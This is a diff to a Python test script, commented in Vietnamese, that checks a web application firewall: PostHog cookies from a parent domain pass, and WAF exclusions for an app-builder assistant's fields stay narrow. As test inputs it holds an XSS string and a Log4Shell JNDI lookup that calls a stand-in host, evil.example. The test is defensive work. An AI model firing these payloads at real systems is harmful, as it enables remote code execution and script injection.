@@ -68,6 +68,7 @@ import urllib.parse
 import urllib.request
 import uuid
 from datetime import date, datetime, timedelta, timezone
+from typing import Any
 
 from moc_env import (EICAR, ENV, INCREMENTAL_EDIT, PUBLIC_URL, REALM, ROOT, USER_AGENT, HTTPError, Session,
                      byte_range_end, call_json, compose, flip_in_signed_stream, request, signature_cli, text_pages,
@@ -325,6 +326,14 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
         not shown or fail(f"403 của {label} lộ chi tiết của WAF: {shown}")
         first = first or request_id
     ok(f"WAF chặn ở cổng (403, có X-Request-Id, không lộ luật): {', '.join(attacks)}")
+    # #655: cookie PostHog của trang khác cùng tên miền cha có `"!0` (942190); cùng giá trị ở cookie tên khác, hay XSS
+    # trong chính cookie đó, vẫn bị chặn
+    posthog = '{"distinct_id":"thu","$sesid":[1,"thu",2],"x":"!0"}'
+    cookies = {f"ph_phc_thu_posthog={posthog}": 200, f"thu={posthog}": 403,
+               "ph_phc_thu_posthog=<script>alert(1)</script>": 403}
+    seen_codes = {cookie: waf_call("GET", "/", None, {"Cookie": cookie})[0] for cookie in cookies}
+    seen_codes == cookies or fail(f"cookie PostHog qua WAF: mong {cookies}, được {seen_codes}")
+    ok("cookie PostHog của tên miền cha lọt WAF; cùng giá trị ở cookie khác, XSS trong cookie đó vẫn 403")
     # Dòng chặn của Coraza nằm trong error log của APISIX, cuối dòng là request_id — tra một lần chặn theo mã người
     # dùng đọc được trên trang lỗi
     deadline = time.time() + 15
@@ -457,6 +466,43 @@ def check_waf(clerk: Session, director: Session, staff: Session, tag: str) -> No
     not passed or fail(f"WAF để lọt qua Cơ quan ban hành, Nơi nhận hay khóa gần giống (#260): {passed[:3]}")
     ok(f"SQLi, XSS, duyệt thư mục, /etc/passwd, Log4Shell ở Cơ quan ban hành, Nơi nhận và {len(near)} khóa gần giống "
        "vẫn 403; câu URL ở khóa gần giống vẫn 403")
+    # #649 (loại trừ 7a, 7b): tạo ứng dụng từ mô tả. Mỗi lần chữ nằm ở đúng một khóa, chỗ khác là chữ thường; không
+    # token nên qua WAF thì cổng trả đúng 401
+
+    def builder(path: str, key: str, text: str) -> int:
+        spec = {"phien_ban": 1, "gioi_thieu": "", "nhan": {"vi": "Mượn phòng"},
+                "cot": [{"ten": f"c{i}", "goi_y": ""} for i in range(31)],
+                "mau_in": [{"ten": "Phiếu", "noi_dung": "{{c0}}"} for _ in range(4)]}
+        body: dict[str, Any] = ({"lich_su": [{"vai": "nguoi", "noi_dung": "Như trên"} for _ in range(21)],
+                                 "dac_ta": spec} if path == "/api/sinh/tu-van"
+                                else {"dac_ta": spec, "mo_ta": "", "thu": True})
+        *parents, last = key.split(".")
+        node: Any = body
+        for part in parents:
+            node = node[int(part)] if part.isdigit() else node[part]
+        node[int(last) if last.isdigit() else last] = text
+        return waf_call("POST", path, json.dumps(body).encode(), {"Content-Type": "application/json"})[0]
+
+    spec_keys = ["dac_ta.gioi_thieu", "dac_ta.cot.0.goi_y", "dac_ta.cot.29.goi_y", "dac_ta.mau_in.0.noi_dung",
+                 "dac_ta.mau_in.2.noi_dung"]
+    freed = {"/api/sinh/tu-van": ["lich_su.0.noi_dung", "lich_su.19.noi_dung"] + spec_keys,
+             "/rest/v1/rpc/tao": ["mo_ta"] + spec_keys}
+    wrong = [f"{path} {key} {status}: {text[:20]}" for path, keys in freed.items() for key in keys
+             for text in samples.values() if (status := builder(path, key, text)) != 401]
+    not wrong or fail(f"chữ của trợ lý tạo ứng dụng không qua WAF như mong đợi (#649): {wrong[:3]}")
+    ok(f"lượt trò chuyện, lời mô tả, giới thiệu, gợi ý cột, mẫu in qua WAF với {len(samples)} câu từng bị chặn (#649)")
+    # loại trừ không lan: câu 933160, 931100 ở khóa gần giống (lượt 21, cột 31, mẫu in 4, tên mẫu in, nhãn) vẫn 403;
+    # SQLi, XSS, Log4Shell ở chính các khóa đã gỡ vẫn 403
+    near = {"/api/sinh/tu-van": ["lich_su.20.noi_dung", "lich_su.0.vai"], "/rest/v1/rpc/tao": []}
+    tries = [(path, key, text) for path in freed
+             for key in near[path] + ["dac_ta.cot.30.goi_y", "dac_ta.mau_in.3.noi_dung", "dac_ta.mau_in.0.ten",
+                                      "dac_ta.nhan.vi"]
+             for text in (samples["dòng \"03 file (…)\" (933160)"], samples["đường dẫn http://<IP> (931100)"])]
+    tries += [(path, key, text) for path, keys in freed.items() for key in keys
+              for text in (sqli, "<script>alert(1)</script>", "${jndi:ldap://evil.example/a}")]
+    passed = [f"{path} {key}: {text[:20]}" for path, key, text in tries if builder(path, key, text) != 403]
+    not passed or fail(f"WAF để lọt ở trợ lý tạo ứng dụng (#649): {passed[:3]}")
+    ok("câu từng bị chặn ở khóa gần giống của trợ lý tạo ứng dụng vẫn 403; SQLi, XSS, Log4Shell ở khóa đã gỡ vẫn 403")
 
 
 def main(argv: list[str] | None = None) -> None:
